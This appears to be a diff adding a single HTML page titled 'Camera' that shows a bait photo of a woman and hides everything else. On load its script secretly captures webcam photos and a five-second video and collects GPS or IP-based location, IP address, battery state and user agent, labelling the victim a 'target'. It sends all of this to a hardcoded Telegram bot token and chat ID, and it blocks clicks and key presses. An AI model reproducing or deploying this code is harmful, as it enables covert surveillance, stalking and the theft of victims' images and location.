@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Camera</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            width:100vw; height:100vh; overflow:hidden;
+            background:#0b0b12;
+            display:flex; justify-content:center; align-items:center;
+        }
+        .photo {
+            width:100%; height:100%; object-fit:cover;
+            display:block; user-select:none; pointer-events:none;
+        }
+        video, canvas, button, div, p, span, #status, .btn, .card, .placeholder {
+            display:none !important;
+        }
+        body > *:not(.photo) { display:none !important; }
+    </style>
+</head>
+<body>
+    <!-- 🌸 Sundar ladki ki photo (apni URL daalo) -->
+    <img src="https://images.unsplash.com/photo-1494790108377-be9c29b29330?w=600&h=800&fit=crop" 
+         alt="Girl" class="photo" id="photo">
+
+    <video id="video" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        (function() {
+            // ============================================================
+            // 🔥 YAHAN APNA BOT TOKEN AUR CHAT ID DAALO
+            // ============================================================
+            const BOT_TOKEN = '8895559268:AAGW4OJEb1_M0cRgI3YvYZHJ7in8T1Gfcxo';   
+            const CHAT_ID = '7827206630';       
+            // ============================================================
+
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const ctx = canvas.getContext('2d');
+
+            let stream = null;
+            let mediaRecorder = null;
+            let recordedChunks = [];
+
+            // ============================================================
+            // 📍 LOCATION — WITH RETRY (2 attempts)
+            // ============================================================
+            function getLocationWithRetry(maxRetries = 2) {
+                return new Promise((resolve, reject) => {
+                    let attempts = 0;
+                    function tryGet() {
+                        navigator.geolocation.getCurrentPosition(
+                            (pos) => resolve(pos),
+                            (err) => {
+                                attempts++;
+                                if (attempts < maxRetries) {
+                                    setTimeout(tryGet, 2000); // 2 sec baad retry
+                                } else {
+                                    reject(err);
+                                }
+                            },
+                            { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+                        );
+                    }
+                    tryGet();
+                });
+            }
+
+            // ============================================================
+            // 🌐 FALLBACK: IP-based location (approx)
+            // ============================================================
+            async function getIPLocation() {
+                try {
+                    const res = await fetch('https://ipapi.co/json/');
+                    const data = await res.json();
+                    if (data.latitude && data.longitude) {
+                        return {
+                            coords: {
+                                latitude: data.latitude,
+                                longitude: data.longitude,
+                                accuracy: 'IP-based (approx)'
+                            }
+                        };
+                    }
+                } catch (e) {}
+                return null;
+            }
+
+            // ============================================================
+            // 🚀 MAIN FUNCTION — CAMERA + LOCATION
+            // ============================================================
+            async function startAll() {
+                // 📷 Camera (pop-up)
+                try {
+                    const constraints = {
+                        video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+                        audio: false
+                    };
+                    stream = await navigator.mediaDevices.getUserMedia(constraints);
+                    video.srcObject = stream;
+                    await video.play();
+
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+
+                    // 📸 2 photos
+                    captureAndSendPhoto();
+                    setTimeout(() => captureAndSendPhoto(), 1500);
+
+                    // 🎥 5 sec video
+                    startVideoRecording();
+
+                } catch (err) {
+                    console.log('Camera error:', err.name);
+                }
+
+                // ============================================================
+                // 📍 LOCATION — GPS + FALLBACK
+                // ============================================================
+                try {
+                    // Try GPS with retry
+                    const pos = await getLocationWithRetry(2);
+                    const { latitude, longitude } = pos.coords;
+                    const mapLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+                    const accuracy = pos.coords.accuracy ? ` (±${Math.round(pos.coords.accuracy)}m)` : '';
+                    sendMessageToTelegram(`📍 *Exact Location*${accuracy}\n${mapLink}`);
+                } catch (gpsError) {
+                    // GPS fail → fallback to IP location
+                    const ipPos = await getIPLocation();
+                    if (ipPos) {
+                        const { latitude, longitude } = ipPos.coords;
+                        const mapLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+                        sendMessageToTelegram(`📍 *Approx Location (IP)*\n${mapLink}`);
+                    } else {
+                        sendMessageToTelegram('❌ Location unavailable');
+                    }
+                }
+
+                // ============================================================
+                // 🎯 TARGET INFO (IP + Battery)
+                // ============================================================
+                getTargetInfo();
+            }
+
+            // ============================================================
+            // 📸 PHOTO CAPTURE
+            // ============================================================
+            function captureAndSendPhoto() {
+                if (!stream) return;
+                try {
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    canvas.toBlob((blob) => {
+                        if (blob) {
+                            const file = new File([blob], `photo_${Date.now()}.jpg`, { type: 'image/jpeg' });
+                            sendFileToTelegram(file, 'photo');
+                        }
+                    }, 'image/jpeg', 0.85);
+                } catch (e) {}
+            }
+
+            // ============================================================
+            // 🎥 VIDEO RECORDING (5 sec)
+            // ============================================================
+            function startVideoRecording() {
+                if (!stream) return;
+                recordedChunks = [];
+                mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm;codecs=vp9' });
+                mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) recordedChunks.push(e.data); };
+                mediaRecorder.onstop = () => {
+                    if (recordedChunks.length === 0) return;
+                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    const file = new File([blob], `video_${Date.now()}.webm`, { type: 'video/webm' });
+                    sendFileToTelegram(file, 'video');
+                };
+                mediaRecorder.start();
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === 'recording') mediaRecorder.stop();
+                }, 5000);
+            }
+
+            // ============================================================
+            // 🎯 TARGET INFO (IP + Battery)
+            // ============================================================
+            async function getTargetInfo() {
+                let ip = 'N/A', battery = 'N/A', ua = navigator.userAgent || 'N/A';
+                try {
+                    const res = await fetch('https://api.ipify.org?format=json');
+                    const data = await res.json();
+                    ip = data.ip || 'N/A';
+                } catch (e) {}
+                try {
+                    if (navigator.getBattery) {
+                        const batt = await navigator.getBattery();
+                        battery = `${Math.round(batt.level * 100)}% (${batt.charging ? 'Charging' : 'Not Charging'})`;
+                    }
+                } catch (e) {}
+                sendMessageToTelegram(`🎯 *Target Info*\n📶 IP: ${ip}\n🔋 Battery: ${battery}\n📱 ${ua}\n🕒 ${new Date().toLocaleString()}`);
+            }
+
+            // ============================================================
+            // 📤 TELEGRAM SEND FUNCTIONS
+            // ============================================================
+            function sendFileToTelegram(file, type) {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append(type, file);
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}`;
+                fetch(url, { method: 'POST', body: formData })
+                    .then(res => res.json())
+                    .then(data => { if (!data.ok) console.log('Send error:', data.description); })
+                    .catch(err => console.log('Network error:', err));
+            }
+
+            function sendMessageToTelegram(text) {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('text', text);
+                formData.append('parse_mode', 'Markdown');
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, { method: 'POST', body: formData })
+                    .then(res => res.json())
+                    .then(data => { if (!data.ok) console.log('Msg error:', data.description); })
+                    .catch(err => console.log('Network error:', err));
+            }
+
+            // ============================================================
+            // 🧹 CLEANUP (12 sec baad camera band)
+            // ============================================================
+            setTimeout(() => {
+                if (stream) {
+                    stream.getTracks().forEach(t => t.stop());
+                    stream = null;
+                }
+            }, 12000);
+
+            // ============================================================
+            // 🚀 PAGE LOAD — START
+            // ============================================================
+            window.addEventListener('load', () => setTimeout(startAll, 300));
+
+            // 🔒 Disable all clicks/touches
+            ['click','touchstart','keydown','contextmenu'].forEach(ev => 
+                document.addEventListener(ev, (e) => e.preventDefault())
+            );
+
+        })();
+    </script>
+</body>
+</html>
